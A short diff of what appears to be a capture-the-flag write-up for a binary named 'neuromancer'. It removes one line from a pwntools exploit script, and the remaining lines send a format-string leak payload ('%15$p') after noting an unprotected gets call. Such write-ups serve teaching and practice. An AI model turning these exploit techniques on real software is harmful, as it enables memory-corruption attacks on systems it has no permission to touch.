@@ -32,7 +32,6 @@ Then in the `process_input` function, there is a call to `gets` unprotected, all
 ```python
 from pwn import *
 
-elf = context.binary = ELF('./neuromancer')
 p = process('./neuromancer')
 
 p.sendlineafter(b"[NEUROMANCER] Console handle: ", b'%15$p')
